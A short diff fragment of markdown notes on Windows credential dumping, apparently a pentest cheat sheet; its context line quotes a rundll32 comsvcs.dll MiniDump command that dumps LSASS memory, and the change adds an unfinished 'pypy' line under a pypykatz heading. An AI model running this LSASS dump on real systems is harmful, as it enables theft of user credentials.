@@ -48,8 +48,7 @@ rundll32 C:\windows\system32\comsvcs.dll, MiniDump <PID OF LSASS> C:\lsass.dmp f
 
 ## Using Pypykatz to extract credentials
 
-
 #### Running `pypykatz`
 ```bash
-
+pypy
 ```
